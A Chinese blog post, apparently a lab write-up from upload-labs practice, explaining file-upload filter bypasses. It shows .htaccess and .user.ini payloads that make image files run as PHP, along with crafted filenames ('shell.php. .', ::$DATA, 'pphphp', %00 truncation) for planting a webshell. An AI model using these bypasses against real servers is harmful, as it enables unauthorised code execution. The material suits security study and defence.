@@ -1,0 +1,639 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  
+  
+  <title>文件上传 | Thy 的博客</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+  <meta name="description" content="做题总结文件上传最核心的两步就是“上传”和“执行”，从重要程度来讲“执行”的重要程度略在上。 上传： 上传主要是要将webshell上传到服务器端，其一般是夹带在图片中，其一般会遇到可能有WAF检测，和后端对上传内容进行正则匹配，难点就是慢慢摸清其拦截的内容和模式，在确定后可能要相对应构造针对的payload来保证后面“执行”步骤不出问题。 执行： 文件上传的难点所在，其有多种执行方式：首先就是后">
+<meta property="og:type" content="article">
+<meta property="og:title" content="文件上传">
+<meta property="og:url" content="https://thyxxaq.github.io/2026/12/09/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/index.html">
+<meta property="og:site_name" content="Thy 的博客">
+<meta property="og:description" content="做题总结文件上传最核心的两步就是“上传”和“执行”，从重要程度来讲“执行”的重要程度略在上。 上传： 上传主要是要将webshell上传到服务器端，其一般是夹带在图片中，其一般会遇到可能有WAF检测，和后端对上传内容进行正则匹配，难点就是慢慢摸清其拦截的内容和模式，在确定后可能要相对应构造针对的payload来保证后面“执行”步骤不出问题。 执行： 文件上传的难点所在，其有多种执行方式：首先就是后">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-01.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-02.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-03.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-01.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-04.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-05.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-06.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-07.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-08.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-09.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-10.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-11.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-12.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-13.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-14.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-15.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-16.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-17.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-18.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-19.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-20.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-21.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-22.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-23.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-24.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-25.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-26.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-27.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-28.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-29.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-30.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-31.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-32.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-33.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-34.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-35.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-36.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-37.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-38.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-39.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-40.png">
+<meta property="og:image" content="https://thyxxaq.github.io/images/file-upload-41.png">
+<meta property="article:published_time" content="2026-12-09T06:56:40.000Z">
+<meta property="article:modified_time" content="2026-12-09T07:10:27.532Z">
+<meta property="article:author" content="Thyxxaq">
+<meta property="article:tag" content="WEB">
+<meta property="article:tag" content="文件上传">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://thyxxaq.github.io/images/file-upload-01.png">
+  
+    <link rel="alternate" href="/atom.xml" title="Thy 的博客" type="application/atom+xml">
+  
+  
+    <link rel="shortcut icon" href="/favicon.png">
+  
+  
+  
+<link rel="stylesheet" href="/css/style.css">
+
+  
+    
+<link rel="stylesheet" href="/fancybox/jquery.fancybox.min.css">
+
+  
+  
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/fork-awesome@1.2.0/css/fork-awesome.min.css">
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+
+<body>
+  <div id="container">
+    <div id="wrap">
+      <header id="header">
+  <div id="banner"></div>
+  <div id="header-outer" class="outer">
+    <div id="header-title" class="inner">
+      <h1 id="logo-wrap">
+        <a href="/" id="logo">Thy 的博客</a>
+      </h1>
+      
+    </div>
+    <div id="header-inner" class="inner">
+      <nav id="main-nav">
+        <a id="main-nav-toggle" class="nav-icon"><span class="fa fa-bars"></span></a>
+        
+          <a class="main-nav-link" href="/">Home</a>
+        
+          <a class="main-nav-link" href="/archives">Archives</a>
+        
+      </nav>
+      <nav id="sub-nav">
+        
+        
+          <a class="nav-icon" href="/atom.xml" title="RSS 订阅"><span class="fa fa-rss"></span></a>
+        
+        <a class="nav-icon nav-search-btn" title="搜索"><span class="fa fa-search"></span></a>
+      </nav>
+      <div id="search-form-wrap">
+        <form action="//google.com/search" method="get" accept-charset="UTF-8" class="search-form"><input type="search" name="q" class="search-form-input" placeholder="搜索"><button type="submit" class="search-form-submit">&#xF002;</button><input type="hidden" name="sitesearch" value="https://thyxxaq.github.io"></form>
+      </div>
+    </div>
+  </div>
+</header>
+
+      <div class="outer">
+        <section id="main"><article id="post-文件上传" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/09/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" class="article-date">
+  <time class="dt-published" datetime="2026-12-09T06:56:40.000Z" itemprop="datePublished">2026-12-09</time>
+</a>
+    
+  <div class="article-category">
+    <a class="article-category-link" href="/categories/WEB/">WEB</a>
+  </div>
+
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 class="p-name article-title" itemprop="headline name">
+      文件上传
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h2 id="做题总结"><a href="#做题总结" class="headerlink" title="做题总结"></a>做题总结</h2><p>文件上传最核心的两步就是“<strong>上传</strong>”和“<strong>执行</strong>”，从重要程度来讲“<strong>执行</strong>”的重要程度略在上。</p>
+<p><strong>上传：</strong></p>
+<p>上传主要是要将webshell上传到服务器端，其一般是夹带在图片中，其一般会遇到可能有WAF检测，和后端对上传内容进行正则匹配，难点就是慢慢摸清其拦截的内容和模式，在确定后可能要相对应构造针对的payload来保证后面“<strong>执行</strong>”步骤不出问题。</p>
+<p><strong>执行：</strong></p>
+<p>文件上传的难点所在，其有多种执行方式：首先就是后缀解析，我们的第一步就是应该测试一下我们上传的后缀可不可以被我们自己控制（一般是在filename后面测试）如果可以被控制那要结合前面的”上传“观察后端对其的解析结果；如果后端对存储后缀有控制那就寻找是否存在LFI漏洞或者通过消息头观察后端服务器尝试对应apache&#x2F;nginx漏洞。</p>
+<blockquote>
+<p><strong>详细 AI 总结</strong></p>
+<p>上传 目标不只是把 webshell 传上去，而是两件事：</p>
+<ul>
+<li>让文件穿过所有前置校验（WAF、MIME、魔数、内容正则）并 真正落地 ；</li>
+<li>从响应里拿到 落地情报 ：存储路径、存储文件名、后缀是怎么来的。</li>
+<li>马一般夹带在合法图片里（图片马 &#x2F; polyglot），保证 MIME 和魔数同时成立。</li>
+<li>摸拦截模式要用控制变量：同一份合法图片，每次只改一个变量（后缀 &#x2F; 文件名 &#x2F; 内容片段），看返回码和 message，定位到底是 名字层、MIME 层、魔数层还是内容层 在拦。</li>
+<li>成功的判据是「落地且可访问」，不是「返回 200」。<br>执行 难点在「让文件真的被解析」，需要三个条件同时成立：<br>① 文件在可访问路径（上传响应已给）；<br>② 命名 &#x2F; 后缀能被目标解析器识别；<br>③ 内容能被解析器执行（短标签、编码等）。</li>
+<li>第一步永远是测 后缀能不能自己控制 ：在 filename 里换后缀，看响应<code>path</code> 的后缀是否原样保留。能控制，就直接拿这个后缀去试解析；不能控制（后端重命名 &#x2F; 强制后缀），才进入第二层。</li>
+<li>第二步是 验证解析 ，别靠肉眼看二进制：用唯一标记做 A&#x2F;B（同内容换后缀），看「标签是否消失 + 长度是否变化 + Content-Type 是否变成脚本类型」。</li>
+<li>只有确认「当前可控后缀都不解析」时，才启用第二层手段：</li>
+<li>中间件解析漏洞：据<code>Server</code> 头 &#x2F; 报错判断是 nginx 还是 Apache，再 针对性验证 ；</li>
+<li>配置文件：Apache 的<code>.htaccess</code> 、PHP 的<code>.user.ini</code> ；</li>
+<li>包含类：LFI 包含上传文件、日志包含、session 文件包含；</li>
+<li>其他：phar 反序列化等。</li>
+<li>别忘了运行时限制：PHP-FPM 的<code>security.limit_extensions</code> 、<code>disable_functions</code> 。<br>两步的关系 上传拿到的<code>path</code> &#x2F; 后缀就是执行的输入；执行发现「这个后缀不解析」，又要回到上传换后缀重传。所以是 闭环迭代 ，不是一次线性流程。</li>
+</ul>
+</blockquote>
+<h2 id="前言："><a href="#前言：" class="headerlink" title="前言："></a>前言：</h2><p>在开始文件上传前，首先我们要清楚我们所配置的环境，其中最重要的就是php的运行方式我们这里phpstudy里一般是mod_php或者fastCGL。</p>
+<p>首先如果你是在windows下配置靶场，那你的php版本就决定了php的运行模式，在php多线程（后面有nts）版本下就默认是fastCGL,php单线程版本（ts）就默认是mod_php模式，两模式下后面通关所需要配置环境的方式不同。下面我是以windows环境下apache环境下fastCGL下为例（小皮自带的php版本全部都是nts版本的，所以理论上来说你如果在windows环境下你不主动去下ts版本那基本只能是fastCGL,再提一嘴在ctf题目中一般靶场都是mod_php，所以其配置也一定要知道，你问Linux系统怎么操作，想必聪明的你一定知道）</p>
+<h2 id="1-验证前后端"><a href="#1-验证前后端" class="headerlink" title="1.验证前后端"></a>1.验证前后端</h2><p>先判断文件合法性校验（检查文件：也就是那个用来判断你所上传文件的类型的代码）1.我们先故意传一个不符合条件的文件，比如说text,php这些不相干的2.再同时用bp抓包  3.看是否能够抓到如果没有抓到就表示该代码未经后端就被执行了    所以八成是前端代码（因为我是新手所以不敢说这么绝对）</p>
+<h2 id="2-图片类型"><a href="#2-图片类型" class="headerlink" title="2.图片类型"></a>2.图片类型</h2><p>1.JPG（JPEG）（(其hex开头：FF D8 FF）</p>
+<p>2.PNG(hex：89 50 4E）</p>
+<p>3.GIF(hex：47 49 46）</p>
+<p>其中GIF的开头可见：GIF89a</p>
+<p>这些图片的hex开头都是固定的，为方便做题与运用，要全记下来(尤其是PNG和JPG)。</p>
+<h2 id="3-理解"><a href="#3-理解" class="headerlink" title="3.理解"></a>3.理解</h2><p>对于请求体中的filename后面的后缀主要是由Web服务器来查看，比如filename如果直接是图片Web服务器就会直接将该文件交给浏览器处理，如果是php它则交给php解析器处理</p>
+<p>在客户端和后端间Web服务器就相当于是联络人</p>
+<p>php代码内部的文件校验是读取请求体中的Content-Type</p>
+<p>而Web服务器是读取请求头里的Content-Type</p>
+<h2 id="补充"><a href="#补充" class="headerlink" title="补充"></a>补充</h2><p>为什么文件上传可以上传文件，就是由前端（浏览器）和http协议还有后端的完美配合。</p>
+<h2 id="4-MIME类型检查"><a href="#4-MIME类型检查" class="headerlink" title="4.MIME类型检查"></a>4.MIME类型检查</h2><p>后端检查请求体中Content-Type</p>
+<h2 id="补充：特殊后缀绕过（php3-php5等）"><a href="#补充：特殊后缀绕过（php3-php5等）" class="headerlink" title="补充：特殊后缀绕过（php3,php5等）"></a>补充：特殊后缀绕过（php3,php5等）</h2><p>可以先参考下面第8点大小写绕过。</p>
+<p>在fastCGL前提下，要先进行环境配置:</p>
+<p>FastCGI 模式下后缀解析需要单独配置，需要改apache的配置文件(php版本我这里用的5.4.45)</p>
+<p>我的路径是：D:\Drivers\xiaopi\phpstudy_pro\Extensions\Apache2.4.39\conf\vhosts\upload_80.conf</p>
+<p><img src="/images/file-upload-01.png" alt="图1"></p>
+<p>然后紧挨小写php的下面添加上</p>
+<p>AddHandler fcgid-script .php3</p>
+<p>FcgidWrapper “D:&#x2F;Drivers&#x2F;xiaopi&#x2F;phpstudy_pro&#x2F;Extensions&#x2F;php&#x2F;php5.4.45nts&#x2F;php-cgi.exe” .php3</p>
+<p>保存即可</p>
+<h2 id="5-htaccess绕过"><a href="#5-htaccess绕过" class="headerlink" title="5..htaccess绕过"></a>5..htaccess绕过</h2><p>注意.htaccess命名时其前面不能有任何字符否则apache不会读取</p>
+<table>
+<thead>
+<tr>
+<th>文件名</th>
+<th>apache读取状态</th>
+<th></th>
+</tr>
+</thead>
+<tbody><tr>
+<td>.htaccess</td>
+<td>读</td>
+<td></td>
+</tr>
+<tr>
+<td>thy.htaccess</td>
+<td>不读</td>
+<td></td>
+</tr>
+</tbody></table>
+<p>所以可以通过源码判断.htaccess是否有用</p>
+<p><img src="/images/file-upload-02.png" alt="图2"></p>
+<p>比如此处在上传文件在储存时会在文件前加入随机命名，此时上传的.htaccess无效。</p>
+<h3 id="环境配置（windows系统下）"><a href="#环境配置（windows系统下）" class="headerlink" title="环境配置（windows系统下）"></a>环境配置（windows系统下）</h3><p>现在php主要以fastCGL和mod_php两种模式运行其中以fastCGL为主流（在Nginx服务器中以其为主要），而在apache中两种模式均可使用，而其的选择主要取决于php版本，当php为ts(一个进程里开多个线程同时处理多个请求）此时apache将会采用mod_php；当php为nts版（一个进程同一时间只处理一个请求，靠开多个进程来并发），此时apache采用fastCGL模式，目前以nts版为主流（在小皮上php已经没有ts版本了,相当于我们只能用fastCGL模式）</p>
+<h4 id="1-mod-php下的-htaccess写法"><a href="#1-mod-php下的-htaccess写法" class="headerlink" title="1.mod_php下的.htaccess写法"></a>1.mod_php下的.htaccess写法</h4><figure class="highlight apache"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="attribute">AddType</span> application/x-httpd-php .jpg .txt</span><br></pre></td></tr></table></figure>
+
+<p>此写法只在mod_php里面生效，而在fastCGL里面没有对应的mod_php板块</p>
+<p>所以无法生效。</p>
+<h4 id="2-FastCGL下的写法（apache专属指令：容器指令）"><a href="#2-FastCGL下的写法（apache专属指令：容器指令）" class="headerlink" title="2.FastCGL下的写法（apache专属指令：容器指令）"></a>2.FastCGL下的写法（apache专属指令：容器指令）</h4><figure class="highlight apache"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="section">&lt;FilesMatch <span class="string">&quot;\.(jpg|txt)$&quot;</span>&gt;</span> //中间的|一定不能用，代替</span><br><span class="line">    <span class="attribute">SetHandler</span> fcgid-script</span><br><span class="line">    <span class="attribute">FcgidWrapper</span> <span class="string">&quot;D:/Drivers/xiaopi/phpstudy_pro/Extensions/php/php5.4.45nts/php-cgi.exe&quot;</span> .jpg</span><br><span class="line"><span class="section">&lt;/FilesMatch&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>解析</p>
+<p>1.&lt;FilesMatch “.(jpg|txt)$”&gt;</p>
+<p>文件匹配器，用来筛选那些文件受影响  .在此处表示正常的点(在apache中单独一个.是匹配任意一个字符）</p>
+<p>（jpg|txt) “|”是或者的意思，$表示以前面这些字符串结尾，确保匹配的是后缀</p>
+<p>“.(jpg|txt)$”就是以.jpg或.txt结尾的文件</p>
+<p>2.<code>SetHandler fcgid-script</code></p>
+<p>告诉 Apache：匹配到的文件不要当普通文件返回，交给 <strong>FastCGI 处理器</strong>处理。相当于给文件贴了个标签「这个要走 PHP 执行」。</p>
+<p>3.<code>FcgidWrapper &quot;路径&quot; .jpg</code></p>
+<p><code>&quot;D:/Drivers/xiaopi/phpstudy_pro/Extensions/php/php5.4.45nts/php-cgi.exe&quot;</code> → 告诉 Apache 具体用哪个程序来执行 PHP。</p>
+<p>FcgidWrapper 指定代理 &#x3D; php-cgi.exe，php-cgi.exe是相当于<strong>代理执行程序(</strong> wrapper )来执行后面的jpg</p>
+<p>4.<code>&lt;/FilesMatch&gt;</code></p>
+<p>闭合标签，表示规则到此结束。</p>
+<h2 id="6-点空格点绕过（利用windows特性）"><a href="#6-点空格点绕过（利用windows特性）" class="headerlink" title="6.点空格点绕过（利用windows特性）"></a>6.点空格点绕过（利用windows特性）</h2><p>Windows会自动去除文件名末尾的点和空格。</p>
+<h3 id="注意"><a href="#注意" class="headerlink" title="注意"></a>注意</h3><p>该特性在高版本php已无效（我自己尝试了至少php7.3.4nts不行，php5.4.45nts可以）</p>
+<h3 id="分析源码"><a href="#分析源码" class="headerlink" title="分析源码"></a>分析源码</h3><p><img src="/images/file-upload-03.png" alt="图3"></p>
+<p>$deny_ext：变量，用于存放禁止的后缀名</p>
+<p>$file_name &#x3D; trim($_FILES[‘upload_file’][‘name’]);对请求体中filename进行首尾去空再放入$file_name变量里面</p>
+<p>$file_name &#x3D; deldot($file_name);主要用于从字符串末尾开始删除连续的点 (<em>.</em>)，直到末尾字符不再是点为止。</p>
+<p>$file_ext &#x3D; strrchr($file_name, ‘.’);在$file_name这个变量里面从左到右最后一个点处分开，取.后面的部分（包括.)然后放入$file_ext（文件后缀）这个变量</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$file_name</span>=<span class="string">&quot;thy1314.php&quot;</span>;</span><br><span class="line"><span class="variable">$file_ext</span> = <span class="title function_ invoke__">strrchr</span>(<span class="variable">$file_name</span>, <span class="string">&#x27;.&#x27;</span>);</span><br><span class="line"><span class="comment">//此时相当于$file_ext=&quot;.php&quot;</span></span><br></pre></td></tr></table></figure>
+
+<p> $file_ext &#x3D; strtolower($file_ext); &#x2F;&#x2F;转换为小写</p>
+<p> $file_ext &#x3D; str_ireplace(‘::$DATA’, ‘’, $file_ext);&#x2F;&#x2F;去除字符串::$DATA</p>
+<p> 最后再对$file_ext首尾去空一次</p>
+<h3 id="核心机理"><a href="#核心机理" class="headerlink" title="核心机理"></a>核心机理</h3><p>$img_path &#x3D; UPLOAD_PATH.’&#x2F;‘.$file_name;</p>
+<p>已知$img-path是最后储存上传文件完整路径的变量，在路径中的后缀很重要（这里是$file_name)它往往决定了服务器对其的处理方式。</p>
+<table>
+<thead>
+<tr>
+<th align="left"><strong>上传的文件名</strong></th>
+<th align="left"><strong>最终路径</strong></th>
+<th align="left"><strong>后缀的作用</strong></th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left"><code>.user.ini</code></td>
+<td align="left"><code>./upload/.user.ini</code></td>
+<td align="left">PHP 读取它当配置文件</td>
+</tr>
+<tr>
+<td align="left"><code>shell.jpg</code></td>
+<td align="left"><code>./upload/shell.jpg</code></td>
+<td align="left">Apache 当图片处理</td>
+</tr>
+<tr>
+<td align="left"><code>shell.php</code></td>
+<td align="left"><code>./upload/shell.php</code></td>
+<td align="left">被当成php执行</td>
+</tr>
+<tr>
+<td align="left"><code>.htaccess</code></td>
+<td align="left"><code>./upload/.htaccess</code></td>
+<td align="left">服务器读取其目录配置</td>
+</tr>
+</tbody></table>
+<h3 id="绕过原因"><a href="#绕过原因" class="headerlink" title="绕过原因"></a>绕过原因</h3><p>if (!in_array($file_ext, $deny_ext))其是用以上得出的$file_ext进行检验，如果我们利用一些写法就可以满足</p>
+<p>其$file_ext不在黑名单里，且可以满足其最终路径后缀是.php从而完成绕过。</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">//令filename=shell.php. .</span></span><br><span class="line"><span class="variable">$file_name</span> = <span class="title function_ invoke__">trim</span>(<span class="variable">$_FILES</span>[<span class="string">&#x27;upload_file&#x27;</span>][<span class="string">&#x27;name&#x27;</span>]);<span class="comment">//$file_name=&quot;shell.php. .&quot;</span></span><br><span class="line">        <span class="variable">$file_name</span> = <span class="title function_ invoke__">deldot</span>(<span class="variable">$file_name</span>);<span class="comment">//$file_name=&quot;shell.php. &quot;</span></span><br><span class="line">        <span class="variable">$file_ext</span> = <span class="title function_ invoke__">strrchr</span>(<span class="variable">$file_name</span>, <span class="string">&#x27;.&#x27;</span>);<span class="comment">//$file_ext=&quot;. &quot;</span></span><br><span class="line">        <span class="variable">$file_ext</span> = <span class="title function_ invoke__">strtolower</span>(<span class="variable">$file_ext</span>); <span class="comment">//无变化</span></span><br><span class="line">        <span class="variable">$file_ext</span> = <span class="title function_ invoke__">str_ireplace</span>(<span class="string">&#x27;::$DATA&#x27;</span>, <span class="string">&#x27;&#x27;</span>, <span class="variable">$file_ext</span>);<span class="comment">//无变化</span></span><br><span class="line">        <span class="variable">$file_ext</span> = <span class="title function_ invoke__">trim</span>(<span class="variable">$file_ext</span>); <span class="comment">//$file_ext=&quot;.&quot;</span></span><br></pre></td></tr></table></figure>
+
+<p>此时$file_ext不在黑名单里面，且$file_name&#x3D;”shell.php. “在windows系统下其会将文件后缀名后的点和空格去掉，从而完成绕过。</p>
+<h2 id="7-”-user-ini”绕过-目录配置，自动前置包含绕过）"><a href="#7-”-user-ini”绕过-目录配置，自动前置包含绕过）" class="headerlink" title="7.”.user.ini”绕过(目录配置，自动前置包含绕过）"></a>7.”.user.ini”绕过(目录配置，自动前置包含绕过）</h2><h3 id="1-背景介绍"><a href="#1-背景介绍" class="headerlink" title="1.背景介绍"></a>1.背景介绍</h3><p>.user.ini属于php的配置文件，其与.htaccess很相似，.htaccess是apache里的目录配置文件，其可以覆盖其主配置httpd-conf,同理.user.ini也可以覆盖其主文件php.ini</p>
+<h3 id="2-绕过原理"><a href="#2-绕过原理" class="headerlink" title="2.绕过原理"></a>2.绕过原理</h3><p>利用php配置中一个叫auto_prepend_file,自动前置包含，设置该配置后在执行任何php文件前会先自动包含指定的文件（注意：不能直接打开指定的文件，因为指定的文件一般都不是php文件是不能运行的，要打开在同一目录或者子目录下的php文件，在upload靶场里自带了一个readme.php,可以通过访问该文件路径来执行指定的文件）</p>
+<h3 id="3-操作过程"><a href="#3-操作过程" class="headerlink" title="3.操作过程"></a>3.操作过程</h3><h4 id="1-先上传一个-user-ini"><a href="#1-先上传一个-user-ini" class="headerlink" title="1.先上传一个.user.ini"></a>1.先上传一个.user.ini</h4><figure class="highlight ini"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="attr">auto_prepend_file</span>=shell.jpg</span><br></pre></td></tr></table></figure>
+
+<h4 id="2-再传入指定文件（shell-jpg"><a href="#2-再传入指定文件（shell-jpg" class="headerlink" title="2.再传入指定文件（shell.jpg)"></a>2.再传入指定文件（shell.jpg)</h4><h4 id="3-再访问readme-php即可"><a href="#3-再访问readme-php即可" class="headerlink" title="3.再访问readme.php即可"></a>3.再访问readme.php即可</h4><h2 id="8-大小写绕过"><a href="#8-大小写绕过" class="headerlink" title="8.大小写绕过"></a>8.大小写绕过</h2><h3 id="环境前提"><a href="#环境前提" class="headerlink" title="环境前提"></a>环境前提</h3><p>在phpstudy+fastCGL的下需要去配置环境（因为phpstudy默认小写php,且fastCGL配置比较严格，如若想绕过则需要改配置）</p>
+<table>
+<thead>
+<tr>
+<th>环境</th>
+<th>大小写能不能绕过</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>windows+fastCGL</td>
+<td>不能（要配置）</td>
+</tr>
+<tr>
+<td>linux+fastCGL</td>
+<td>不能（要配置）</td>
+</tr>
+<tr>
+<td>windows+mod_php</td>
+<td>能</td>
+</tr>
+<tr>
+<td>linux+mod_php</td>
+<td>能</td>
+</tr>
+</tbody></table>
+<h3 id="环境配置"><a href="#环境配置" class="headerlink" title="环境配置"></a>环境配置</h3><p>（此处注意版本目测php7.3.4nts不可用）</p>
+<p>FastCGI 模式下后缀解析需要单独配置，需要改apache的配置文件</p>
+<p>我的路径是：D:\Drivers\xiaopi\phpstudy_pro\Extensions\Apache2.4.39\conf\vhosts\upload_80.conf</p>
+<p><img src="/images/file-upload-01.png" alt="图4"></p>
+<p>然后紧挨小写php的下面添加上</p>
+<p>AddHandler fcgid-script .PHP</p>
+<p>FcgidWrapper “D:&#x2F;Drivers&#x2F;xiaopi&#x2F;phpstudy_pro&#x2F;Extensions&#x2F;php&#x2F;php5.4.45nts&#x2F;php-cgi.exe” .PHP</p>
+<p>保存即可（上面这个路径一定要注意斜杠的方向啊，别用错了，还有路径要用自己的）</p>
+<h3 id="代码前提"><a href="#代码前提" class="headerlink" title="代码前提"></a>代码前提</h3><p>首先一定要是文件后缀（$file_ext)审核，其次在处理文件后缀时没有strtolower函数</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">//没有  $file_ext = strtolower($file_ext);</span></span><br><span class="line"><span class="comment">//需要  if (!in_array($file_ext, $deny_ext))</span></span><br></pre></td></tr></table></figure>
+
+<h2 id="9-’-DATA’绕过"><a href="#9-’-DATA’绕过" class="headerlink" title="9.’::$DATA’绕过"></a>9.’::$DATA’绕过</h2><h3 id="前言"><a href="#前言" class="headerlink" title="前言"></a>前言</h3><p>此绕过仅支持在windows系统下，::$DATA（大小写均可）是windows NTFS文件系统的特性叫备用数据流</p>
+<p>当直接在URL里面输入在后缀后面，一般是直接查看其源文件但不执行任何操作(比如直接查看php的源码)</p>
+<p>能否查看主要取决于apache的版本了(在apache2.2时可以查看，但是现在的新版本比如说apache2.4.39此漏洞已被修复)  虽然源码查看被修复，但是其在文件上传依然可以用（当然也要其校验代码没有对::$DATA出手）</p>
+<h3 id="操作"><a href="#操作" class="headerlink" title="操作"></a>操作</h3><p>BP抓包后在filename里的文件加上后缀::DATA即可</p>
+<p>注意：在访问图片路径时要去掉::data</p>
+<h3 id="绕过原理"><a href="#绕过原理" class="headerlink" title="绕过原理"></a>绕过原理</h3><p>在upload靶场的$file_ext获取时因为添加了后缀::data,所以最后得到$file_ext为.php::data</p>
+<p>后面当函数move_uploaded_file（windows NTFS）在保存文件时发现::data是数据流标识，然后其就自动将其去掉（当然还有一个前提：最终贮存文件的路径命名要是$file_ext）</p>
+<h2 id="10-双写绕过"><a href="#10-双写绕过" class="headerlink" title="10.双写绕过"></a>10.双写绕过</h2><h3 id="绕过环境"><a href="#绕过环境" class="headerlink" title="绕过环境"></a>绕过环境</h3><p>其校验方式类似黑名单，其本质是利用函数：str_ireplace来对违规后缀进行替换</p>
+<p><img src="/images/file-upload-04.png" alt="图5"></p>
+<h3 id="绕过操作"><a href="#绕过操作" class="headerlink" title="绕过操作"></a>绕过操作</h3><p>我们先观察其设定的违规后缀（就是要被替换的后缀），我们的目的是上传php文件，所以我们要想办法让最后文件以php后缀被保存，因此在这里我们构建文件后缀为  .pphphp</p>
+<h3 id="绕过原因-1"><a href="#绕过原因-1" class="headerlink" title="绕过原因"></a>绕过原因</h3><p>主要利用此代码中的str_ireplace函数只会执行一次，再对应其将会被替换的违规后缀来构建特定后缀，从而完成绕过。</p>
+<h2 id="11-白名单（GET-00绕过）"><a href="#11-白名单（GET-00绕过）" class="headerlink" title="11.白名单（GET%00绕过）"></a>11.白名单（GET%00绕过）</h2><h3 id="环境前提-1"><a href="#环境前提-1" class="headerlink" title="环境前提"></a>环境前提</h3><p>此绕过对php版本有严格要求，php版本需要小于5.3.4</p>
+<p>同时php.ini中的magic_quotes_gpc必须off</p>
+<blockquote>
+<p><strong>为什么该配置要关：</strong></p>
+<p>该配置是对HTTP请求进行转义的一个安全相关的配置，如果开启该配置，%00的截断效果将无效。</p>
+</blockquote>
+<p><img src="/images/file-upload-05.png" alt="图6"></p>
+<p>当然前提条件是我们要能操控上传的路径（%00只是起一个截断作用）比如说在最终路径前一定可以被我们控制</p>
+<p>比如说前面有GET或POST这两个超全局变量</p>
+<p><img src="/images/file-upload-06.png" alt="图7"></p>
+<h3 id="绕过操作-1"><a href="#绕过操作-1" class="headerlink" title="绕过操作"></a>绕过操作</h3><p>一般%00阻断绕过都是搭配白名单（此处以upload靶场pass12为例）</p>
+<p>此处利用后缀为jpg的webshell上传并抓包（jpg后缀主要是用来绕过白名单校验的）</p>
+<p><img src="/images/file-upload-07.png" alt="图8"></p>
+<p>利用GET变量构造一个对应的文件后缀，再使用%00隔断后面的jpg路径</p>
+<p>放包即上传成功，最后访问路径的时候不要忘记把%00包括在内的路径全部删除。</p>
+<p><img src="/images/file-upload-08.png" alt="图9"></p>
